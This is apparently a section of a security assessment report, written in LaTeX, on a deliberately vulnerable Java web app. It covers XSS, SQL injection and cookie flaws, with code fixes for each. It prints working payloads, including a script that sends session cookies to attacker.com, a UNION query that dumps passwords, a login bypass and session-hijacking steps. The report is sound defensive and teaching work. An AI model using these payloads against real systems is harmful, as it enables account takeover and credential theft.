@@ -1,0 +1,510 @@
+\lstset{
+  basicstyle=\ttfamily\footnotesize,
+  breaklines=true,
+  columns=fullflexible,
+  frame=single,
+  xleftmargin=0.5em,
+  xrightmargin=0.5em,
+  aboveskip=8pt,
+  belowskip=8pt,
+  numbers=none,
+  keepspaces=true,
+  showstringspaces=false
+}
+
+\section{XSS, SQLi, and Cookies}
+
+This section covers the analysis of four JVL functionalities: Forum, Login, Password Recovery, and Change Info. For each, we identify XSS, SQL injection, and cookie-related vulnerabilities using static analysis (SpotBugs with FindSecBugs) and dynamic penetration testing (OWASP ZAP), demonstrate their exploitation, and present the corresponding fixes.
+
+% ─────────────────────────────────────────────
+\subsection{Forum}
+
+Static analysis with SpotBugs detected two vulnerability classes in the forum-related files: Cross-Site Scripting (XSS) and SQL Injection (SQLi).
+
+\subsubsection{Forum XSS}
+
+The same persistent/stored XSS vulnerability exists across \texttt{forum.jsp}, \texttt{forumposts.jsp}, and \texttt{forumUsersList.jsp}. Data fetched from the database is printed directly into HTML with no escaping. A payload injected once fires on all three pages (see Figures~\ref{fig:forum_spot1} and~\ref{fig:forum_simple_exploit}).
+
+\vspace{0.5em}
+\textbf{Vulnerable code:}
+
+\begin{minipage}[t]{0.48\textwidth}
+\texttt{forum.jsp}:
+\begin{lstlisting}[language=Java]
+out.print("<td><a href='forumposts.jsp
+  ?postid="+rs.getString("postid")+"'>"
+  +rs.getString("title")+"</a></td>");
+out.print("<a href='UserDetails.jsp
+  ?username="+rs.getString("user")+"'>"
+  +rs.getString("user")+"</a>");
+// else branch also affected
+out.print(rs.getString("user"));
+\end{lstlisting}
+\end{minipage}
+\hfill
+\begin{minipage}[t]{0.48\textwidth}
+\texttt{forumposts.jsp}:
+\begin{lstlisting}[language=Java]
+out.print("<b>Title:"
+  +rs.getString("title")+"</b>");
+out.print("Posted By "
+  +rs.getString("user"));
+out.print("Content:"
+  +rs.getString("content"));
+\end{lstlisting}
+\texttt{forumUsersList.jsp}:
+\begin{lstlisting}[language=Java]
+out.print("<a href='UserDetails.jsp
+  ?username="+rs.getString("username")
+  +"'>"+rs.getString("username")
+  +"</a>");
+\end{lstlisting}
+\end{minipage}
+
+\vspace{0.5em}
+\textbf{Exploit:} Post with \texttt{<script>alert(1)</script>} as the title. The script is stored in the DB and executes for every user visiting any of the three pages (persistent/stored XSS). A real attacker would silently exfiltrate session cookies:
+
+\begin{lstlisting}
+<script>fetch('https://attacker.com/steal?c='+document.cookie)</script>
+\end{lstlisting}
+
+\vspace{0.5em}
+\textbf{Fix:} Add import \texttt{org.apache.commons.text.StringEscapeUtils} and escape all DB output before printing:
+
+\begin{minipage}[t]{0.48\textwidth}
+\texttt{forum.jsp}:
+\begin{lstlisting}[language=Java]
+String safeTitle = StringEscapeUtils
+  .escapeHtml4(rs.getString("title"));
+String safePostId = StringEscapeUtils
+  .escapeHtml4(rs.getString("postid"));
+String safeUsername = StringEscapeUtils
+  .escapeHtml4(rs.getString("user"));
+\end{lstlisting}
+\end{minipage}
+\hfill
+\begin{minipage}[t]{0.48\textwidth}
+\texttt{forumposts.jsp} and \texttt{forumUsersList.jsp}:
+\begin{lstlisting}[language=Java]
+String safeTitle = StringEscapeUtils
+  .escapeHtml4(rs.getString("title"));
+String safeUser = StringEscapeUtils
+  .escapeHtml4(rs.getString("user"));
+String safeContent = StringEscapeUtils
+  .escapeHtml4(rs.getString("content"));
+String safeUsername = StringEscapeUtils
+  .escapeHtml4(rs.getString("username"));
+\end{lstlisting}
+\end{minipage}
+
+
+\subsubsection{Forum SQLi}
+
+Raw user input is concatenated directly into SQL queries in \texttt{forum.jsp} and \texttt{forumposts.jsp}.
+
+\vspace{0.5em}
+\begin{minipage}[t]{0.48\textwidth}
+\textbf{Vulnerable:}
+\begin{lstlisting}[language=Java]
+// forum.jsp
+stmt.executeUpdate(
+  "INSERT into posts(content,title,user)
+  values ('"+content+"','"+title
+  +"','"+user+"')");
+
+// forumposts.jsp
+rs = stmt.executeQuery(
+  "select * from posts where postid="
+  +postid);
+\end{lstlisting}
+\end{minipage}
+\hfill
+\begin{minipage}[t]{0.48\textwidth}
+\textbf{Fix:}
+\begin{lstlisting}[language=Java]
+// forum.jsp
+PreparedStatement ps =
+  con.prepareStatement(
+  "INSERT INTO posts(content,title,user)
+  VALUES (?,?,?)");
+ps.setString(1, content);
+ps.setString(2, title);
+ps.setString(3, safeUser);
+
+// forumposts.jsp
+PreparedStatement ps =
+  con.prepareStatement(
+  "SELECT * FROM posts WHERE postid=?");
+ps.setInt(1, Integer.parseInt(postid));
+\end{lstlisting}
+\end{minipage}
+
+\vspace{0.5em}
+\textbf{Exploit for \texttt{forum.jsp}:} Using the following as the title inserts a fake post bypassing session-based user assignment:
+
+\begin{lstlisting}
+test','hacker'), ('injected content','injected title','hacker2'); --
+\end{lstlisting}
+
+\vspace{0.5em}
+\textbf{Exploit for \texttt{forumposts.jsp}:} The \texttt{postid} URL parameter is directly injectable:
+
+\begin{lstlisting}
+/forumposts.jsp?postid=1 UNION SELECT null,username,password,null FROM users--
+\end{lstlisting}
+
+\vspace{0.5em}
+See Figures~\ref{fig:forum_sqli_simple_exploit} and~\ref{fig:forum_sqli1_fix} for the exploit result and SpotBugs verification after the fix.
+
+\subsubsection{Forum Cookies}
+
+The forum pages do not set any cookies themselves. However, every page that relies on the HTTP session is affected by the insecure \texttt{JSESSIONID} cookie configuration described in Section~\ref{sec:session_cookie}. Because the session cookie lacks the \texttt{HttpOnly} flag, the stored XSS vulnerability in the forum can be exploited to steal the session cookie via \texttt{document.cookie}, hijacking any visitor's session. Application-level cookie issues are covered in Section~\ref{sec:login_cookies}.
+
+% ─────────────────────────────────────────────
+\subsection{Login}
+
+\subsubsection{Login XSS}
+
+Two XSS vulnerabilities were found in \texttt{login.jsp} (see Figure~\ref{fig:login_spot1}).
+
+\vspace{0.5em}
+\begin{minipage}[t]{0.48\textwidth}
+\textbf{Vulnerable:}
+\begin{lstlisting}[language=Java]
+// cookie values printed raw
+out.print(username);
+out.print(password);
+
+// err param printed raw
+if(request.getParameter("err")!=null){
+  out.print(
+    request.getParameter("err"));
+}
+\end{lstlisting}
+\end{minipage}
+\hfill
+\begin{minipage}[t]{0.48\textwidth}
+\textbf{Fix:}
+\begin{lstlisting}[language=Java]
+out.print(StringEscapeUtils
+  .escapeHtml4(username));
+out.print(StringEscapeUtils
+  .escapeHtml4(password));
+
+if(request.getParameter("err")!=null){
+  out.print(StringEscapeUtils
+    .escapeHtml4(
+      request.getParameter("err")));
+}
+\end{lstlisting}
+\end{minipage}
+
+\vspace{0.5em}
+\textbf{Exploit 1 (Cookie XSS):} Set the \texttt{username} cookie via browser console then visit the login page:
+
+\begin{lstlisting}
+document.cookie = "username=<script>alert('XSS')</script>"
+\end{lstlisting}
+
+\vspace{0.5em}
+\textbf{Exploit 2 (Reflected XSS):} Visit the following URL directly (see Figure~\ref{fig:login_simple_exploit1}):
+
+\begin{lstlisting}
+https://localhost:8081/login.jsp?err=<script>alert(1)</script>
+\end{lstlisting}
+
+\subsubsection{Login SQLi}
+
+Both \texttt{AdminLogin} and \texttt{LoginValidator} concatenate raw credentials into SQL queries (see Figure~\ref{fig:login_sqli1}).
+
+\vspace{0.5em}
+\begin{minipage}[t]{0.48\textwidth}
+\textbf{Vulnerable:}
+\begin{lstlisting}[language=Java]
+// AdminLogin
+rs = stmt.executeQuery(
+  "select * from users where username='"
+  +user+"' and password='"+pass
+  +"' and privilege='admin'");
+
+// LoginValidator
+rs = stmt.executeQuery(
+  "select * from users where username='"
+  +user+"' and password='"+pass+"'");
+\end{lstlisting}
+\end{minipage}
+\hfill
+\begin{minipage}[t]{0.48\textwidth}
+\textbf{Fix:}
+\begin{lstlisting}[language=Java]
+// AdminLogin
+PreparedStatement ps =
+  con.prepareStatement(
+  "SELECT * FROM users WHERE
+  username=? AND password=?
+  AND privilege='admin'");
+ps.setString(1, user);
+ps.setString(2, pass);
+
+// LoginValidator
+PreparedStatement ps =
+  con.prepareStatement(
+  "SELECT * FROM users WHERE
+  username=? AND password=?");
+ps.setString(1, user);
+ps.setString(2, pass);
+\end{lstlisting}
+\end{minipage}
+
+\vspace{0.5em}
+\textbf{Exploit:} The following username bypasses authentication entirely without knowing the password:
+
+\begin{lstlisting}
+admin' OR 1=1 --
+\end{lstlisting}
+
+\vspace{0.5em}
+This produces:
+
+\begin{lstlisting}[language=SQL]
+select * from users where username='admin' OR 1=1 --' and password='...'
+\end{lstlisting}
+
+\subsubsection{Login Cookies}
+\label{sec:login_cookies}
+
+\paragraph{Session cookie misconfiguration.}
+\label{sec:session_cookie}
+The application's \texttt{web.xml} does not include a \texttt{<cookie-config>} block, so the Jetty server creates the \texttt{JSESSIONID} cookie with default settings: no \texttt{HttpOnly} and no \texttt{SameSite} attribute. ZAP flags both issues on every page that initiates or continues a session (see Figure~\ref{fig:jsessionid_zap}). Since all four analysed functionalities depend on this session cookie, the impact is application-wide.
+
+\vspace{0.5em}
+
+\begin{minipage}[t]{0.48\textwidth}
+\textbf{Vulnerable} (\texttt{web.xml}):
+\begin{lstlisting}
+<web-app>
+  <!-- no session-config -->
+</web-app>
+\end{lstlisting}
+\end{minipage}
+\hfill
+\begin{minipage}[t]{0.48\textwidth}
+\textbf{Fix} (\texttt{web.xml}):
+\begin{lstlisting}
+<session-config>
+  <cookie-config>
+    <http-only>true</http-only>
+    <secure>true</secure>
+  </cookie-config>
+</session-config>
+\end{lstlisting}
+\end{minipage}
+
+\vspace{0.5em}
+\textbf{Exploit -- Session Hijacking:} Because \texttt{JSESSIONID} lacks the \texttt{HttpOnly} flag, it is readable via JavaScript. Combined with the stored XSS in the Forum, an attacker can steal a victim's session:
+
+\begin{enumerate}
+  \item The attacker creates a forum post with a malicious title:
+\begin{lstlisting}
+<script>fetch('https://attacker.com/steal?c='+document.cookie)</script>
+\end{lstlisting}
+  \item When any user visits the forum, the script executes silently and sends their \texttt{JSESSIONID} to the attacker's server.
+  \item The attacker opens a browser, sets the stolen cookie in the developer console:
+\begin{lstlisting}
+document.cookie = "JSESSIONID=<stolen_value>; path=/"
+\end{lstlisting}
+  \item After refreshing the page, the attacker is fully authenticated as the victim without knowing their password (see Figure~\ref{fig:session_hijack}).
+\end{enumerate}
+
+\noindent After applying the \texttt{web.xml} fix, \texttt{document.cookie} no longer exposes the \texttt{JSESSIONID}, preventing the JavaScript-based exfiltration step (see Figure~\ref{fig:session_hijack_fix}).
+
+\vspace{0.5em}
+
+\paragraph{Application cookies.}
+Both \texttt{AdminLogin} and \texttt{LoginValidator} create cookies without \texttt{HttpOnly} or \texttt{Secure} flags. Additionally, \texttt{LoginValidator} stores the plaintext password in a cookie (see Figures~\ref{fig:login_cookies} and~\ref{fig:login_full_fix}).
+
+\vspace{0.5em}
+\begin{minipage}[t]{0.48\textwidth}
+\textbf{Vulnerable:}
+\begin{lstlisting}[language=Java]
+Cookie privilege =
+  new Cookie("privilege","user");
+Cookie username =
+  new Cookie("username", user);
+Cookie password =
+  new Cookie("password", pass);
+response.addCookie(privilege);
+response.addCookie(username);
+response.addCookie(password);
+\end{lstlisting}
+\end{minipage}
+\hfill
+\begin{minipage}[t]{0.48\textwidth}
+\textbf{Fix:}
+\begin{lstlisting}[language=Java]
+Cookie privilege =
+  new Cookie("privilege","user");
+privilege.setHttpOnly(true);
+privilege.setSecure(true);
+
+Cookie username =
+  new Cookie("username", user);
+username.setHttpOnly(true);
+username.setSecure(true);
+
+// password cookie removed entirely
+\end{lstlisting}
+\end{minipage}
+
+\vspace{0.5em}
+Three problems are present:
+\begin{enumerate}
+  \item No \texttt{HttpOnly} flag, so cookies are accessible via JavaScript.
+  \item No \texttt{Secure} flag, so cookies are sent over plain HTTP.
+  \item Password stored in plaintext in a cookie.
+\end{enumerate}
+
+\vspace{0.5em}
+Combined with the XSS vulnerabilities above, an attacker steals all cookies via:
+
+\begin{lstlisting}
+<script>fetch('https://attacker.com/steal?c='
+  +document.cookie)</script>
+\end{lstlisting}
+
+% ─────────────────────────────────────────────
+\subsection{Password Recovery}
+
+\subsubsection{Password Recovery XSS}
+
+In \texttt{ForgotPassword.jsp}, the username and password fetched from the database are printed raw (see Figure~\ref{fig:forgot_password_spot1}).
+
+\vspace{0.5em}
+\begin{minipage}[t]{0.48\textwidth}
+\textbf{Vulnerable:}
+\begin{lstlisting}[language=Java]
+out.print("Hello "
+  +rs.getString("username")
+  +", Your Password is: "
+  +rs.getString("password"));
+\end{lstlisting}
+\end{minipage}
+\hfill
+\begin{minipage}[t]{0.48\textwidth}
+\textbf{Fix:}
+\begin{lstlisting}[language=Java]
+out.print("Hello "
+  +StringEscapeUtils.escapeHtml4(
+    rs.getString("username"))
+  +", Your Password is: "
+  +StringEscapeUtils.escapeHtml4(
+    rs.getString("password")));
+\end{lstlisting}
+\end{minipage}
+
+\vspace{0.5em}
+\textbf{Exploit:} Register an account with \texttt{<script>alert('XSS')</script>} as the username, then trigger password recovery for that account.
+
+\subsubsection{Password Recovery SQLi}
+
+Both \texttt{ForgotPassword.jsp} and \texttt{changepassword.jsp} concatenate raw input into SQL (see Figures~\ref{fig:forgotpassword_sqli1} and~\ref{fig:changepassword_sqli1}).
+
+\vspace{0.5em}
+\begin{minipage}[t]{0.48\textwidth}
+\textbf{Vulnerable:}
+\begin{lstlisting}[language=Java]
+// ForgotPassword.jsp
+rs = stmt.executeQuery(
+  "select * from users where username='"
+  +request.getParameter("username")
+  .trim()+"' and secret='"
+  +request.getParameter("secret")+"'");
+
+// changepassword.jsp
+stmt.executeUpdate(
+  "Update users set password='"+pass
+  +"' where id="+id);
+\end{lstlisting}
+\end{minipage}
+\hfill
+\begin{minipage}[t]{0.48\textwidth}
+\textbf{Fix:}
+\begin{lstlisting}[language=Java]
+// ForgotPassword.jsp
+PreparedStatement ps =
+  con.prepareStatement(
+  "SELECT * FROM users WHERE
+  username=? AND secret=?");
+ps.setString(1, request
+  .getParameter("username").trim());
+ps.setString(2, request
+  .getParameter("secret"));
+
+// changepassword.jsp
+PreparedStatement ps =
+  con.prepareStatement(
+  "UPDATE users SET password=?
+  WHERE id=?");
+ps.setString(1, pass);
+ps.setInt(2, Integer.parseInt(id));
+\end{lstlisting}
+\end{minipage}
+
+\vspace{0.5em}
+\textbf{Exploit for \texttt{ForgotPassword.jsp}:} Enter \texttt{admin} as username and \texttt{' OR '1'='1} as the secret. Returns admin's password without knowing the secret answer.
+
+\textbf{Exploit for \texttt{changepassword.jsp}:} Enter \texttt{anything' WHERE id=1; --} as the new password. Updates the admin's password instead of the logged-in user's.
+
+\subsubsection{Password Recovery Cookies}
+
+The password recovery pages do not create or modify cookies. However, they are affected by the insecure \texttt{JSESSIONID} configuration described in Section~\ref{sec:session_cookie}: the session cookie used to track the logged-in user during the recovery flow lacks \texttt{HttpOnly} and \texttt{SameSite} attributes. The fix in \texttt{web.xml} (Section~\ref{sec:session_cookie}) applies here as well.
+
+% ─────────────────────────────────────────────
+\subsection{Change Info}
+
+\subsubsection{Change Info XSS}
+No XSS vulnerability was found. The \texttt{info} parameter is only used in a SQL statement and never printed back to the page.
+
+\subsubsection{Change Info SQLi}
+
+The \texttt{change-info.jsp} page concatenates raw input into UPDATE statements (see Figure~\ref{fig:changeinfo_sqli1}).
+
+\vspace{0.5em}
+\begin{minipage}[t]{0.48\textwidth}
+\textbf{Vulnerable:}
+\begin{lstlisting}[language=Java]
+stmt.executeUpdate(
+  "Update users set about='"+info
+  +"' where id="+id);
+
+stmt.executeUpdate(
+  "Update users set email='"+email
+  +"' where id="+id);
+\end{lstlisting}
+\end{minipage}
+\hfill
+\begin{minipage}[t]{0.48\textwidth}
+\textbf{Fix:}
+\begin{lstlisting}[language=Java]
+PreparedStatement ps =
+  con.prepareStatement(
+  "UPDATE users SET about=?
+  WHERE id=?");
+ps.setString(1, info);
+ps.setInt(2, Integer.parseInt(id));
+
+PreparedStatement ps2 =
+  con.prepareStatement(
+  "UPDATE users SET email=?
+  WHERE id=?");
+ps2.setString(1, email);
+ps2.setInt(2, Integer.parseInt(id));
+\end{lstlisting}
+\end{minipage}
+
+\vspace{0.5em}
+\textbf{Exploit:} Enter \texttt{anything' WHERE id=1; --} as the info field. Overwrites the admin's \texttt{about} field instead of the logged-in user's.
+
+\subsubsection{Change Info Cookies}
+
+Similarly to the other functionalities, \texttt{change-info.jsp} does not set cookies but relies on the \texttt{JSESSIONID} session cookie to identify the user (via \texttt{session.getAttribute("userid")}). The missing \texttt{HttpOnly} and \texttt{SameSite} flags on this cookie (Section~\ref{sec:session_cookie}) mean that a session hijacking attack could allow an attacker to change another user's information. The global fix in \texttt{web.xml} addresses this.
